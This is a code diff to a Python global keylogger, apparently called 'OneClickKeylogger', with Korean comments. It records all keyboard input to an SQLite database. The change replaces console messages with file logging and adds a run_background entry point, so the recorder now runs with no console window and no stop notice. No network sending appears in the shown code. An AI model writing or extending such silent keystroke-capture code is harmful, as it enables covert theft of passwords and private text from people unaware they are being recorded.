@@ -1,4 +1,7 @@
 import getpass
+import logging
+from logging.handlers import RotatingFileHandler
+import os
 import queue
 import sqlite3
 import threading
@@ -13,6 +16,11 @@ SAVE_INTERVAL = 1.0
 MAX_SAVE_FAILURES = 3
 MAX_BUFFERED_EVENTS = 4096
 MAX_BUFFERED_CHARS = 65536
+LOG_MAX_BYTES = 256 * 1024
+LOGGER = logging.getLogger("one_click.keylogger")
+LOGGER.propagate = False
+if not LOGGER.handlers:
+    LOGGER.addHandler(logging.NullHandler())
 
 
 class KeyLogger:
@@ -128,7 +136,10 @@ class KeyLogger:
                     self._halt_locked(
                         f"DB 저장 {self.consecutive_failures}회 연속 실패"
                     )
-            print(f"DB 저장 실패: {error}", flush=True)
+            LOGGER.warning(
+                "DB 저장 실패: %s",
+                getattr(error, "sqlite_errorname", type(error).__name__),
+            )
             return False
 
         with self._buffer_lock:
@@ -144,9 +155,9 @@ class KeyLogger:
             suppress=False,
         )
 
-        print(f"전역 키보드 입력 기록 시작 / ID: {RECORD_ID}", flush=True)
-        print(f"DB: {DB_PATH}", flush=True)
-        print("변경된 입력을 1초마다 저장합니다. 종료: Ctrl+C", flush=True)
+        LOGGER.info("전역 키보드 입력 기록 시작")
+        LOGGER.info("DB: %s", DB_PATH)
+        LOGGER.info("변경된 입력을 1초마다 저장합니다.")
 
         started = False
         final_saved = False
@@ -159,7 +170,7 @@ class KeyLogger:
                 if not self.save_pending() and self.stop_event.is_set():
                     break
         except KeyboardInterrupt:
-            print("\n입력 기록을 중지합니다.")
+            LOGGER.info("입력 기록을 중지합니다.")
         finally:
             with self._buffer_lock:
                 self._accepting = False
@@ -172,14 +183,13 @@ class KeyLogger:
                 # 수집 중지 후 한 번만 최종 저장합니다. 재시도 한도를 늘리지 않습니다.
                 final_saved = self.save_pending()
                 if not final_saved:
-                    print(
-                        f"종료 시 저장 실패: 입력 {self.buffered_chars}자가 "
-                        "DB에 저장되지 않았습니다.",
-                        flush=True,
+                    LOGGER.error(
+                        "종료 시 저장 실패: 입력 %d자가 DB에 저장되지 않았습니다.",
+                        self.buffered_chars,
                     )
 
         if self.failure_reason is not None:
-            print(f"입력 기록 중지: {self.failure_reason}", flush=True)
+            LOGGER.error("입력 기록 중지: %s", self.failure_reason)
         # 중단 직후 최종 저장이 성공해도 장애/입력 누락 사실을 성공으로 숨기지 않습니다.
         return 1 if self.failure_reason is not None or not final_saved else 0
 
@@ -211,8 +221,8 @@ def main():
         return KeyLogger(connection).run()
 
     except (sqlite3.Error, OSError) as error:
-        print(f"실행 오류: {error}", flush=True)
-        print(f"저장 경로와 폴더 쓰기 권한을 확인하세요: {DB_PATH}", flush=True)
+        LOGGER.error("실행 오류: %s", type(error).__name__)
+        LOGGER.error("저장 경로와 폴더 쓰기 권한을 확인하세요: %s", DB_PATH)
         return 1
 
     finally:
@@ -220,5 +230,41 @@ def main():
             connection.close()
 
 
+def run_background(log_path=None):
+    """콘솔 없이 상태를 기록합니다. 키 입력 원문과 예외 원문은 로그에 쓰지 않습니다."""
+    if log_path is None:
+        local_data = os.environ.get("LOCALAPPDATA")
+        base = Path(local_data) if local_data else Path.home() / "AppData" / "Local"
+        log_path = base / "OneClickKeylogger" / "keylogger.log"
+    else:
+        log_path = Path(log_path)
+
+    try:
+        log_path.parent.mkdir(parents=True, exist_ok=True)
+        handler = RotatingFileHandler(
+            log_path, maxBytes=LOG_MAX_BYTES, backupCount=1, encoding="utf-8"
+        )
+    except (OSError, ValueError):
+        # 진단 로그를 준비하지 못한 경우 수집을 시작하지 않습니다.
+        return 1
+
+    handler.setFormatter(logging.Formatter("%(asctime)s %(levelname)s %(message)s"))
+    previous_level = LOGGER.level
+    LOGGER.setLevel(logging.INFO)
+    LOGGER.addHandler(handler)
+    try:
+        try:
+            exit_code = main()
+        except Exception as error:
+            LOGGER.error("예상하지 못한 실행 오류: %s", type(error).__name__)
+            exit_code = 1
+        LOGGER.info("프로그램 종료 코드: %d", exit_code)
+        return exit_code
+    finally:
+        LOGGER.removeHandler(handler)
+        LOGGER.setLevel(previous_level)
+        handler.close()
+
+
 if __name__ == "__main__":
-    raise SystemExit(main())
+    raise SystemExit(run_background())
